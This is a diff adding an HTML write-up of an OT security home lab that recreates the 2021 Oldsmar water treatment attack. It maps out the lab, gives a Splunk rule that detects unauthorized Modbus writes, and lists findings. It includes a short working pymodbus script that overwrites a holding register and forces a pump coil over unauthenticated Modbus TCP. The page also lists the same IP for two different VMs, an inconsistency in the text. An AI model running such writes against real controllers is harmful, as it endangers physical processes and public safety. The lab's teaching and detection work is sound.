@@ -1,0 +1,675 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1.0">
+<title>OT Security Lab — Unauthorized Modbus Write Simulation & Detection</title>
+<style>
+:root {
+  --bg: #0D1117;
+  --surface: #161B22;
+  --surface2: #1C2128;
+  --border: #30363D;
+  --green: #00FF9C;
+  --green-dim: #00C47A;
+  --blue: #58A6FF;
+  --red: #FF4444;
+  --orange: #FFA500;
+  --yellow: #FFD700;
+  --text: #E6EDF3;
+  --text-dim: #8B949E;
+  --purple: #BC8CFF;
+  --teal: #39D3C3;
+}
+
+* { box-sizing: border-box; margin: 0; padding: 0; }
+html { scroll-behavior: smooth; }
+body {
+  background: var(--bg);
+  color: var(--text);
+  font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+  line-height: 1.65;
+}
+
+/* TOPBAR */
+.topbar {
+  background: var(--surface);
+  border-bottom: 1px solid var(--border);
+  padding: 12px 24px;
+  display: flex;
+  align-items: center;
+  gap: 14px;
+  position: sticky;
+  top: 0;
+  z-index: 100;
+}
+.topbar .dot { width: 12px; height: 12px; border-radius: 50%; }
+.topbar nav { margin-left: auto; display: flex; gap: 20px; }
+.topbar nav a { color: var(--text-dim); text-decoration: none; font-size: .88em; transition: color .15s; }
+.topbar nav a:hover { color: var(--green); }
+
+/* HERO */
+.hero {
+  padding: 80px 24px 60px;
+  text-align: center;
+  max-width: 860px;
+  margin: 0 auto;
+}
+.hero .eyebrow {
+  font-size: .78em;
+  font-weight: 700;
+  letter-spacing: .14em;
+  text-transform: uppercase;
+  color: var(--green);
+  margin-bottom: 16px;
+}
+.hero h1 {
+  font-size: clamp(1.8em, 4vw, 2.8em);
+  font-weight: 800;
+  line-height: 1.2;
+  margin-bottom: 20px;
+  background: linear-gradient(135deg, var(--text) 0%, var(--teal) 100%);
+  -webkit-background-clip: text;
+  -webkit-text-fill-color: transparent;
+  background-clip: text;
+}
+.hero p {
+  font-size: 1.08em;
+  color: var(--text-dim);
+  max-width: 640px;
+  margin: 0 auto 32px;
+}
+.hero-tags {
+  display: flex;
+  flex-wrap: wrap;
+  gap: 8px;
+  justify-content: center;
+  margin-bottom: 32px;
+}
+.tag {
+  background: var(--surface2);
+  border: 1px solid var(--border);
+  padding: 4px 12px;
+  border-radius: 20px;
+  font-size: .8em;
+  color: var(--text-dim);
+  font-family: "SF Mono", Monaco, Consolas, monospace;
+}
+.tag.green { border-color: var(--green); color: var(--green); }
+.tag.red { border-color: var(--red); color: var(--red); }
+.tag.blue { border-color: var(--blue); color: var(--blue); }
+
+/* STAT BAR */
+.stat-bar {
+  display: flex;
+  justify-content: center;
+  gap: 0;
+  border: 1px solid var(--border);
+  border-radius: 10px;
+  overflow: hidden;
+  max-width: 700px;
+  margin: 0 auto 70px;
+}
+.stat {
+  flex: 1;
+  padding: 18px 16px;
+  text-align: center;
+  border-right: 1px solid var(--border);
+  background: var(--surface);
+}
+.stat:last-child { border-right: none; }
+.stat .num { font-size: 1.5em; font-weight: 800; color: var(--green); font-family: "SF Mono", Monaco, Consolas, monospace; }
+.stat .lbl { font-size: .76em; color: var(--text-dim); margin-top: 2px; }
+
+/* SECTION WRAPPER */
+.section { max-width: 920px; margin: 0 auto; padding: 0 24px 70px; }
+.section-head {
+  display: flex;
+  align-items: center;
+  gap: 12px;
+  margin-bottom: 28px;
+  padding-bottom: 14px;
+  border-bottom: 1px solid var(--border);
+}
+.section-head .num {
+  background: var(--green);
+  color: var(--bg);
+  width: 28px;
+  height: 28px;
+  border-radius: 6px;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  font-weight: 800;
+  font-size: .85em;
+  flex-shrink: 0;
+}
+.section-head h2 { font-size: 1.3em; color: var(--text); }
+
+/* CARDS */
+.card {
+  background: var(--surface);
+  border: 1px solid var(--border);
+  border-radius: 10px;
+  padding: 20px 22px;
+  margin-bottom: 14px;
+}
+.card h3 {
+  font-size: 1em;
+  color: var(--green);
+  margin-bottom: 10px;
+  font-family: "SF Mono", Monaco, Consolas, monospace;
+}
+.card p { color: var(--text-dim); font-size: .93em; }
+.card strong { color: var(--text); }
+
+.grid-2 { display: grid; grid-template-columns: 1fr 1fr; gap: 14px; }
+.grid-3 { display: grid; grid-template-columns: repeat(3, 1fr); gap: 14px; }
+
+/* STACK DIAGRAM */
+.stack-diagram { margin: 0 0 24px; }
+.stack-level {
+  padding: 14px 18px;
+  margin: 4px 0;
+  border-radius: 8px;
+  border-left: 4px solid;
+  display: flex;
+  justify-content: space-between;
+  align-items: center;
+  flex-wrap: wrap;
+  gap: 8px;
+}
+.stack-level .left .name { font-weight: 700; font-size: .95em; }
+.stack-level .left .desc { font-size: .82em; opacity: .8; margin-top: 2px; }
+.stack-level .right {
+  font-size: .78em;
+  background: rgba(0,0,0,.3);
+  padding: 4px 10px;
+  border-radius: 4px;
+  font-family: "SF Mono", Monaco, Consolas, monospace;
+  text-align: right;
+}
+.sl5 { background: rgba(188,140,255,.08); border-color: var(--purple); }
+.sl4 { background: rgba(88,166,255,.08); border-color: var(--blue); }
+.idmz { background: rgba(255,68,68,.12); border-color: var(--red); }
+.sl3 { background: rgba(57,211,195,.08); border-color: var(--teal); }
+.sl2 { background: rgba(57,211,195,.1); border-color: var(--teal); }
+.sl1 { background: rgba(0,255,156,.1); border-color: var(--green); }
+.sl0 { background: rgba(0,255,156,.06); border-color: var(--green-dim); }
+.arrow-down { text-align: center; color: var(--text-dim); margin: 2px 0; font-size: .9em; }
+
+/* THREAT TABLE */
+.threat-table { width: 100%; border-collapse: collapse; font-size: .9em; }
+.threat-table th { background: var(--surface2); color: var(--green); padding: 10px 14px; text-align: left; border-bottom: 1px solid var(--border); }
+.threat-table td { padding: 10px 14px; border-bottom: 1px solid var(--border); color: var(--text-dim); vertical-align: top; }
+.threat-table td:first-child { color: var(--text); font-weight: 600; }
+.threat-table tr:last-child td { border-bottom: none; }
+
+/* CODE BLOCKS */
+.code-block {
+  background: var(--surface2);
+  border: 1px solid var(--border);
+  border-radius: 8px;
+  overflow: hidden;
+  margin: 16px 0;
+}
+.code-header {
+  background: var(--surface);
+  padding: 8px 16px;
+  font-size: .78em;
+  color: var(--text-dim);
+  border-bottom: 1px solid var(--border);
+  font-family: "SF Mono", Monaco, Consolas, monospace;
+  display: flex;
+  align-items: center;
+  gap: 8px;
+}
+.code-header .lang { color: var(--green); }
+pre {
+  padding: 18px;
+  overflow-x: auto;
+  font-size: .84em;
+  font-family: "SF Mono", Monaco, Consolas, monospace;
+  line-height: 1.6;
+  color: var(--text);
+}
+.kw { color: var(--purple); }
+.fn { color: var(--blue); }
+.st { color: var(--yellow); }
+.cm { color: var(--text-dim); font-style: italic; }
+.num-c { color: var(--orange); }
+
+/* ATTACK CHAIN */
+.chain {
+  display: flex;
+  flex-direction: column;
+  gap: 0;
+  margin: 20px 0;
+}
+.chain-step {
+  display: flex;
+  align-items: flex-start;
+  gap: 16px;
+  padding: 16px 0;
+  border-bottom: 1px solid var(--border);
+}
+.chain-step:last-child { border-bottom: none; }
+.chain-step .icon {
+  width: 36px;
+  height: 36px;
+  border-radius: 8px;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  font-size: 1.1em;
+  flex-shrink: 0;
+}
+.chain-step .content .title { font-weight: 700; font-size: .95em; color: var(--text); }
+.chain-step .content .detail { font-size: .88em; color: var(--text-dim); margin-top: 3px; }
+.chain-step .content .technique { font-size: .78em; color: var(--text-dim); font-family: "SF Mono", Monaco, Consolas, monospace; margin-top: 4px; padding: 2px 8px; background: var(--surface2); border-radius: 4px; display: inline-block; }
+
+/* FINDINGS */
+.finding {
+  background: var(--surface);
+  border: 1px solid var(--border);
+  border-radius: 10px;
+  padding: 20px 22px;
+  margin-bottom: 14px;
+  border-left: 4px solid var(--green);
+}
+.finding .fnum { font-size: .75em; color: var(--green); font-weight: 800; text-transform: uppercase; letter-spacing: .08em; margin-bottom: 6px; }
+.finding h3 { font-size: 1em; color: var(--text); margin-bottom: 8px; }
+.finding p { font-size: .92em; color: var(--text-dim); }
+.finding p strong { color: var(--text); }
+
+/* SPLUNK RULE */
+.splunk-rule { background: #0D1117; border: 1px solid #00C47A; border-radius: 8px; overflow: hidden; }
+.splunk-header { background: #001a0e; padding: 8px 16px; font-size: .78em; color: var(--green); font-family: monospace; border-bottom: 1px solid #00C47A; }
+
+/* FOOTER */
+footer {
+  border-top: 1px solid var(--border);
+  padding: 32px 24px;
+  text-align: center;
+  color: var(--text-dim);
+  font-size: .85em;
+}
+footer a { color: var(--green); text-decoration: none; }
+
+/* NOTE BOX */
+.note-box {
+  background: rgba(255,165,0,.06);
+  border: 1px solid rgba(255,165,0,.3);
+  border-radius: 8px;
+  padding: 14px 18px;
+  font-size: .88em;
+  color: var(--text-dim);
+  margin: 16px 0;
+}
+.note-box::before { content: "NOTE  "; color: var(--orange); font-weight: 800; }
+
+@media (max-width: 640px) {
+  .grid-2, .grid-3 { grid-template-columns: 1fr; }
+  .stat-bar { flex-direction: column; }
+  .stat { border-right: none; border-bottom: 1px solid var(--border); }
+  .stat:last-child { border-bottom: none; }
+  .stack-level { flex-direction: column; }
+  .stack-level .right { text-align: left; }
+}
+</style>
+</head>
+<body>
+
+<!-- TOPBAR -->
+<div class="topbar">
+  <div class="dot" style="background:#FF5F57;"></div>
+  <div class="dot" style="background:#FFBD2E;"></div>
+  <div class="dot" style="background:#28CA41;"></div>
+  <span style="font-size:.82em;color:var(--text-dim);font-family:monospace;margin-left:6px;">ot-security-lab</span>
+  <nav>
+    <a href="#threat">Threat Model</a>
+    <a href="#arch">Architecture</a>
+    <a href="#attack">Attack</a>
+    <a href="#detection">Detection</a>
+    <a href="#findings">Findings</a>
+  </nav>
+</div>
+
+<!-- HERO -->
+<div class="hero">
+  <div class="eyebrow">OT Security Lab</div>
+  <h1>Simulating and Detecting Unauthorized Modbus Writes in a Water Treatment Environment</h1>
+  <p>A hands-on home lab replicating the 2021 Oldsmar, Florida water treatment attack using OpenPLC, Ignition SCADA, pymodbus, and Splunk across a segmented VMware environment.</p>
+  <div class="hero-tags">
+    <span class="tag green">Modbus TCP</span>
+    <span class="tag green">OpenPLC v4</span>
+    <span class="tag blue">Ignition SCADA</span>
+    <span class="tag blue">Splunk</span>
+    <span class="tag red">ICS Security</span>
+    <span class="tag red">ATT&amp;CK for ICS</span>
+    <span class="tag">pymodbus</span>
+    <span class="tag">Wireshark</span>
+    <span class="tag">VMware</span>
+  </div>
+</div>
+
+<div class="stat-bar">
+  <div class="stat"><div class="num">3</div><div class="lbl">VMs</div></div>
+  <div class="stat"><div class="num">502</div><div class="lbl">Modbus Port</div></div>
+  <div class="stat"><div class="num">FC6</div><div class="lbl">Attack Vector</div></div>
+  <div class="stat"><div class="num">0</div><div class="lbl">Auth Required</div></div>
+  <div class="stat"><div class="num">110x</div><div class="lbl">Oldsmar NaOH Spike</div></div>
+</div>
+
+<!-- SECTION 1: THREAT MODEL -->
+<div class="section" id="threat">
+  <div class="section-head">
+    <div class="num">1</div>
+    <h2>Threat Model: The Oldsmar Water Treatment Attack</h2>
+  </div>
+
+  <p style="color:var(--text-dim);margin-bottom:20px;font-size:.95em;">
+    This lab is built around one real-world incident. Understanding what happened at Oldsmar in February 2021 explains every design decision in this environment.
+  </p>
+
+  <table class="threat-table" style="background:var(--surface);border-radius:10px;overflow:hidden;border:1px solid var(--border);">
+    <thead><tr><th>Detail</th><th>Value</th></tr></thead>
+    <tbody>
+      <tr><td>Date</td><td>February 5, 2021</td></tr>
+      <tr><td>Target</td><td>City of Oldsmar, Florida — municipal water treatment plant</td></tr>
+      <tr><td>Population at risk</td><td>~15,000 residents</td></tr>
+      <tr><td>Initial access method</td><td>TeamViewer remote desktop with shared credentials. No MFA.</td></tr>
+      <tr><td>What the attacker changed</td><td>Sodium hydroxide (lye) setpoint raised from 100 ppm to 11,100 ppm. A 110x increase above safe drinking water limits.</td></tr>
+      <tr><td>How it was detected</td><td>An on-shift operator saw the cursor moving on the HMI screen without his input and watched the setpoint change in real time. He reversed it manually.</td></tr>
+      <tr><td>Automated detection</td><td>None. No alert fired at any stage of the attack.</td></tr>
+      <tr><td>Physical impact</td><td>None. Operator intervened before water entered the distribution system.</td></tr>
+    </tbody>
+  </table>
+
+  <div class="note-box" style="margin-top:18px;">
+    The attack used no custom malware, no zero-day exploit, and no sophisticated tooling. It used a leaked password and an unmonitored remote access tool. The detection gap was not a technical limitation. It was an absence of monitoring. This lab builds what was missing.
+  </div>
+</div>
+
+<!-- SECTION 2: ARCHITECTURE -->
+<div class="section" id="arch">
+  <div class="section-head">
+    <div class="num">2</div>
+    <h2>Lab Architecture</h2>
+  </div>
+
+  <div class="grid-2" style="margin-bottom:24px;">
+    <div class="card">
+      <h3>Ubuntu Server VM — The PLC</h3>
+      <p><strong>IP:</strong> 192.168.10.30<br><strong>Software:</strong> OpenPLC Runtime v4<br><strong>Role:</strong> Runs the water pump ladder logic. Exposes Modbus TCP on port 502. Hosts Splunk Enterprise for detection.<br><br>This is the equivalent of a PLC bolted to a panel in a real water treatment plant.</p>
+    </div>
+    <div class="card">
+      <h3>Windows 11 VM — The Control Room</h3>
+      <p><strong>IP:</strong> 192.168.10.30<br><strong>Software:</strong> OpenPLC Editor, Ignition SCADA<br><strong>Role:</strong> Engineering workstation for writing PLC logic. Ignition SCADA polls the PLC and renders the HMI screen the operator would use.<br><br>This is the equivalent of the EWS and HMI station an operator sits in front of.</p>
+    </div>
+    <div class="card">
+      <h3>Kali Linux VM — The Attacker</h3>
+      <p><strong>IP:</strong> 192.168.10.40<br><strong>Software:</strong> pymodbus, modbus-cli, Wireshark, Metasploit<br><strong>Role:</strong> Simulates an unauthorized client connecting to the PLC's Modbus TCP port and writing to process registers.<br><br>Represents any unauthorized device that can reach port 502.</p>
+    </div>
+    <div class="card">
+      <h3>VMware Host-Only Network</h3>
+      <p><strong>Subnet:</strong> 192.168.10.0/24<br><strong>Role:</strong> Simulates the OT network segment. All three VMs share this segment, replicating a flat OT network without segmentation controls.<br><br>Intentionally flat to demonstrate why segmentation matters.</p>
+    </div>
+  </div>
+
+  <h3 style="color:var(--text);font-size:1em;margin-bottom:14px;font-family:monospace;color:var(--green);">// Purdue Model — Where This Lab Sits</h3>
+
+  <div class="stack-diagram">
+    <div class="stack-level sl5">
+      <div class="left"><div class="name">Level 5 — Enterprise Network</div><div class="desc">Corporate IT, internet, email, M365</div></div>
+      <div class="right">Not in lab scope</div>
+    </div>
+    <div class="arrow-down">|</div>
+    <div class="stack-level sl4">
+      <div class="left"><div class="name">Level 4 — Business Network</div><div class="desc">Site IT at the plant building</div></div>
+      <div class="right">Not in lab scope</div>
+    </div>
+    <div class="arrow-down">|</div>
+    <div class="stack-level idmz">
+      <div class="left"><div class="name">INDUSTRIAL DMZ — Security Boundary</div><div class="desc">Jump servers, historian replica, firewalls. Everything must pass through here.</div></div>
+      <div class="right">Simulated by<br>VMware isolation</div>
+    </div>
+    <div class="arrow-down">|</div>
+    <div class="stack-level sl3">
+      <div class="left"><div class="name">Level 3 — Site Operations</div><div class="desc">Historian, Engineering Workstations</div></div>
+      <div class="right">Ignition Historian<br>OpenPLC Editor (EWS)</div>
+    </div>
+    <div class="arrow-down">|</div>
+    <div class="stack-level sl2">
+      <div class="left"><div class="name">Level 2 — Supervisory Control</div><div class="desc">SCADA servers, HMI screens, operator view</div></div>
+      <div class="right">Ignition SCADA<br>Perspective HMI</div>
+    </div>
+    <div class="arrow-down">|</div>
+    <div class="stack-level sl1">
+      <div class="left"><div class="name">Level 1 — Basic Control</div><div class="desc">PLCs, RTUs, IEDs — the controllers</div></div>
+      <div class="right">OpenPLC Runtime v4<br>Modbus TCP :502</div>
+    </div>
+    <div class="arrow-down">|</div>
+    <div class="stack-level sl0">
+      <div class="left"><div class="name">Level 0 — Physical Process</div><div class="desc">Pumps, valves, sensors, actuators</div></div>
+      <div class="right">Simulated in<br>PLC memory registers</div>
+    </div>
+  </div>
+</div>
+
+<!-- SECTION 3: WHAT WAS BUILT -->
+<div class="section" id="built">
+  <div class="section-head">
+    <div class="num">3</div>
+    <h2>What Was Built</h2>
+  </div>
+
+  <h3 style="color:var(--green);font-family:monospace;font-size:.95em;margin-bottom:12px;">// PLC Ladder Logic — Water Pump Control</h3>
+  <p style="color:var(--text-dim);font-size:.92em;margin-bottom:16px;">The program implements a standard pump start/stop seal-in circuit written in IEC 61131-3 Ladder Diagram. This is the most common single rung of ladder logic found in water treatment pump stations.</p>
+
+  <table class="threat-table" style="background:var(--surface);border-radius:10px;overflow:hidden;border:1px solid var(--border);margin-bottom:20px;">
+    <thead><tr><th>Variable</th><th>IEC Address</th><th>Modbus Register</th><th>Type</th><th>Description</th></tr></thead>
+    <tbody>
+      <tr><td>START_BTN</td><td>%IX0.0</td><td>Discrete Input 10001</td><td>Digital Input</td><td>Normally open start contact</td></tr>
+      <tr><td>STOP_BTN</td><td>%IX0.1</td><td>Discrete Input 10002</td><td>Digital Input</td><td>Normally closed stop contact</td></tr>
+      <tr><td>PUMP_MOTOR</td><td>%QX0.0</td><td>Coil 00001</td><td>Digital Output</td><td>Motor coil with seal-in contact</td></tr>
+      <tr><td>TANK_LEVEL</td><td>%IW0</td><td>Holding Register 40001</td><td>Analog Input</td><td>Tank fill level 0-100%</td></tr>
+      <tr><td>INLET_VALVE</td><td>%QX0.1</td><td>Coil 00002</td><td>Digital Output</td><td>Inlet valve open/close</td></tr>
+    </tbody>
+  </table>
+
+  <div class="code-block">
+    <div class="code-header"><span class="lang">LADDER DIAGRAM</span> rung_1_pump_sealin.ld</div>
+    <pre>
+  START_BTN    PUMP_MOTOR(R)    STOP_BTN
+    --| |-------(  )--------------|/|----( )
+         |
+    PUMP_MOTOR
+    --| |--
+
+<span class="cm">// Rung logic:
+// Pump starts when START_BTN is pressed AND pump is not already running
+// PUMP_MOTOR seal-in contact keeps rung true after button release
+// STOP_BTN (normally closed) breaks rung on press, de-energizes motor
+// This is the exact pattern used at water utility pump stations</span></pre>
+  </div>
+
+  <div class="note-box">
+    The PUMP_MOTOR coil (Modbus Coil 00001) is an attack target. A Modbus FC5 Write Coil command forces it TRUE or FALSE regardless of process state, bypassing all interlocks and logic. Writing FALSE at a real plant stops water flow to the distribution network.
+  </div>
+
+  <h3 style="color:var(--green);font-family:monospace;font-size:.95em;margin-bottom:12px;margin-top:28px;">// Runtime — OpenPLC v4 Architecture</h3>
+
+  <div class="grid-2">
+    <div class="card">
+      <h3>REST API Server (Port 8443)</h3>
+      <p>Python/Flask HTTPS interface. Handles program upload from the Editor, compilation triggers, runtime start/stop. <strong>No browser web interface.</strong> OpenPLC v4 is API-only, a significant change from v3 which had a full web dashboard. All configuration goes through the Editor or direct API calls.</p>
+    </div>
+    <div class="card">
+      <h3>PLC Runtime Core (Port 502)</h3>
+      <p>C++ execution engine running deterministic scan cycles with SCHED_FIFO priority scheduling. Executes compiled IEC 61131-3 programs. Exposes Modbus TCP slave interface on port 502 for SCADA and field device communication. No authentication on the Modbus interface.</p>
+    </div>
+  </div>
+</div>
+
+<!-- SECTION 4: ATTACK -->
+<div class="section" id="attack">
+  <div class="section-head">
+    <div class="num">4</div>
+    <h2>Attack Simulation</h2>
+  </div>
+
+  <p style="color:var(--text-dim);font-size:.93em;margin-bottom:24px;">The attack replicates the Oldsmar pattern: unauthorized network access to the Modbus TCP interface followed by write commands to process registers. No credentials required at any stage.</p>
+
+  <h3 style="color:var(--green);font-family:monospace;font-size:.9em;margin-bottom:14px;">// Attack Chain</h3>
+  <div class="chain">
+    <div class="chain-step">
+      <div class="icon" style="background:rgba(255,68,68,.15);">🔍</div>
+      <div class="content">
+        <div class="title">Reconnaissance — Enumerate All Registers</div>
+        <div class="detail">Connect to port 502, read all coils and holding registers. No authentication, no challenge. Full process visibility in seconds.</div>
+        <div class="technique">FC01 Read Coils | FC03 Read Holding Registers | T0840 Network Connection Enumeration</div>
+      </div>
+    </div>
+    <div class="chain-step">
+      <div class="icon" style="background:rgba(255,68,68,.15);">✍️</div>
+      <div class="content">
+        <div class="title">Manipulation — Overwrite Tank Level Setpoint</div>
+        <div class="detail">Write value 110 to Holding Register 0. Tank level register jumps to 110%, above all configured alarm thresholds. HMI alarm fires on the operator screen.</div>
+        <div class="technique">FC06 Write Single Register | T0836 Modify Parameter | T0855 Unauthorized Command Message</div>
+      </div>
+    </div>
+    <div class="chain-step">
+      <div class="icon" style="background:rgba(255,68,68,.15);">⚡</div>
+      <div class="content">
+        <div class="title">Forced Actuator State — Override Pump Logic</div>
+        <div class="detail">Write TRUE to Coil 0, forcing PUMP_MOTOR on regardless of process logic or interlocks. Process control is now entirely in the attacker's hands.</div>
+        <div class="technique">FC05 Write Single Coil | T0827 Loss of Control</div>
+      </div>
+    </div>
+  </div>
+
+  <div class="code-block" style="margin-top:20px;">
+    <div class="code-header"><span class="lang">PYTHON</span> attack_simulation.py — Oldsmar pattern replication</div>
+    <pre><span class="kw">from</span> pymodbus.client <span class="kw">import</span> ModbusTcpClient
+<span class="kw">import</span> time
+
+TARGET  = <span class="st">"192.168.10.30"</span>
+PORT    = <span class="num-c">502</span>
+UNIT_ID = <span class="num-c">1</span>
+
+<span class="cm"># No credentials. No handshake. No authentication.
+# Modbus TCP accepts commands from any TCP client.</span>
+client = ModbusTcpClient(TARGET, port=PORT)
+client.connect()
+
+<span class="cm"># Step 1: Reconnaissance</span>
+result = client.read_holding_registers(<span class="num-c">0</span>, <span class="num-c">10</span>, unit=UNIT_ID)
+<span class="fn">print</span>(<span class="st">f"[*] Register dump: {result.registers}"</span>)
+
+<span class="cm"># Step 2: Overwrite setpoint (Oldsmar: 100 ppm to 11,100 ppm)
+# Lab equivalent: tank level register 0 to 110%</span>
+client.write_register(<span class="num-c">0</span>, <span class="num-c">110</span>, unit=UNIT_ID)
+<span class="fn">print</span>(<span class="st">"[!] Setpoint overwritten. HMI alarm should be active."</span>)
+
+<span class="cm"># Step 3: Force actuator state</span>
+client.write_coil(<span class="num-c">0</span>, <span class="kw">True</span>, unit=UNIT_ID)
+<span class="fn">print</span>(<span class="st">"[!] PUMP_MOTOR forced ON. Process control lost."</span>)
+
+client.close()</pre>
+  </div>
+</div>
+
+<!-- SECTION 5: DETECTION -->
+<div class="section" id="detection">
+  <div class="section-head">
+    <div class="num">5</div>
+    <h2>Detection</h2>
+  </div>
+
+  <p style="color:var(--text-dim);font-size:.93em;margin-bottom:20px;">Detection operates passively. No packets are sent to the PLC. Traffic is mirrored from the network switch to a monitoring tool that parses Modbus at the application layer and identifies anomalous function codes from unexpected source IPs.</p>
+
+  <div class="grid-2" style="margin-bottom:24px;">
+    <div class="card">
+      <h3>What the attack looks like in Wireshark</h3>
+      <p>Filter: <code style="background:var(--surface2);padding:2px 6px;border-radius:3px;font-family:monospace;">modbus</code><br><br>
+      Legitimate SCADA polling: <strong>FC3</strong> Read Holding Registers from 192.168.10.30<br><br>
+      The attack: <strong>FC6</strong> Write Single Register from <strong>192.168.10.40</strong><br><br>
+      Source IP is the only differentiator. The packet structure is identical.</p>
+    </div>
+    <div class="card">
+      <h3>Detection logic</h3>
+      <p>Alert condition: any Modbus write function code (FC5, FC6, FC15, FC16) originating from any IP that is not the authorized SCADA master.<br><br>This rule would have fired at Oldsmar within seconds of the attacker's first write command, before any chemical change reached the distribution system.</p>
+    </div>
+  </div>
+
+  <div class="splunk-rule">
+    <div class="splunk-header">Splunk SPL — Unauthorized Modbus Write Detection</div>
+    <pre style="padding:18px;font-size:.83em;font-family:monospace;color:#E6EDF3;">index=ot_network dest_port=502
+| rex field=_raw <span class="st">"Function Code: (?&lt;fc&gt;\d+)"</span>
+| where fc IN (<span class="st">"5"</span>, <span class="st">"6"</span>, <span class="st">"15"</span>, <span class="st">"16"</span>)
+| where src_ip != <span class="st">"192.168.10.30"</span>
+| eval severity = <span class="st">"CRITICAL"</span>
+| eval description = <span class="st">"Unauthorized Modbus write from "</span> + src_ip
+| eval threat_model = <span class="st">"Oldsmar-style setpoint manipulation"</span>
+| table _time, src_ip, dest_ip, fc, description, threat_model
+| sort -_time</pre>
+  </div>
+
+  <table class="threat-table" style="background:var(--surface);border-radius:10px;overflow:hidden;border:1px solid var(--border);margin-top:20px;">
+    <thead><tr><th>ATT&amp;CK for ICS Tactic</th><th>Technique</th><th>Detected in Lab</th></tr></thead>
+    <tbody>
+      <tr><td>Initial Access</td><td>T0822 Remote Services</td><td style="color:var(--orange);">Partial (network logs)</td></tr>
+      <tr><td>Impair Process Control</td><td>T0836 Modify Parameter</td><td style="color:var(--green);">Yes — FC6 write alert</td></tr>
+      <tr><td>Inhibit Response Function</td><td>T0838 Modify Alarm Settings</td><td style="color:var(--green);">Yes — setpoint change alert</td></tr>
+      <tr><td>Impact</td><td>T0827 Loss of Control</td><td style="color:var(--green);">Yes — forced coil state alert</td></tr>
+    </tbody>
+  </table>
+</div>
+
+<!-- SECTION 6: FINDINGS -->
+<div class="section" id="findings">
+  <div class="section-head">
+    <div class="num">6</div>
+    <h2>Key Findings</h2>
+  </div>
+
+  <div class="finding">
+    <div class="fnum">Finding 01</div>
+    <h3>Modbus TCP provides zero access control at the protocol level</h3>
+    <p>The connection from Kali to OpenPLC required nothing beyond a standard TCP socket open to port 502. No credentials, no certificate, no session token, no challenge. The first packet after connection was already a valid Modbus read request. <strong>Source IP is the only differentiator between a legitimate SCADA poll and an attacker's write command.</strong> This makes network segmentation the primary defense mechanism, not the protocol itself.</p>
+  </div>
+
+  <div class="finding">
+    <div class="fnum">Finding 02</div>
+    <h3>The attack and legitimate SCADA traffic are protocol-identical</h3>
+    <p>A Modbus FC6 write from 192.168.10.40 is byte-for-byte identical to an FC6 write from 192.168.10.30 except for the IP header. The PLC has no way to distinguish the two. <strong>Detection must happen at the network layer, not at the device.</strong> This is why passive monitoring tools that baseline communication pairs are the correct approach for OT detection, not host-based controls.</p>
+  </div>
+
+  <div class="finding">
+    <div class="fnum">Finding 03</div>
+    <h3>Passive detection works without disrupting operations</h3>
+    <p>The Splunk detection rule operates entirely on mirrored network traffic. It sends no packets to the PLC, introduces no latency into the control loop, and requires no agent on the OT device. <strong>This is the correct detection model for environments where active security tooling risks crashing legacy equipment.</strong></p>
+  </div>
+
+  <div class="finding">
+    <div class="fnum">Finding 04</div>
+    <h3>The Engineering Workstation is the highest-value target in the environment</h3>
+    <p>The OpenPLC Editor connected to the runtime on port 8443, authenticated, and pushed new PLC logic in a single operation. From a security standpoint this is unrestricted write access to a running industrial control system. <strong>Compromise of the EWS is equivalent to compromise of every PLC it has ever connected to.</strong> This is the Stuxnet attack vector, and it requires no Modbus knowledge, only access to the EWS itself.</p>
+  </div>
+</div>
+
+<!-- FOOTER -->
+<footer>
+  <p style="margin-bottom:8px;">
+    <a href="README.md">README</a> &nbsp;|&nbsp;
+    <a href="DIAGRAMS.md">Diagrams</a> &nbsp;|&nbsp;
+    <a href="NOTES.md">Lab Notes</a> &nbsp;|&nbsp;
+    <a href="attack_simulation.py">Attack Script</a>
+  </p>
+  <p>Built on VMware &bull; OpenPLC Runtime v4 &bull; Ignition SCADA &bull; pymodbus &bull; Splunk</p>
+  <p style="margin-top:6px;color:#555;">OT Security Lab &bull; github.com/CodePsychologist/ot-security-lab</p>
+</footer>
+
+</body>
+</html>
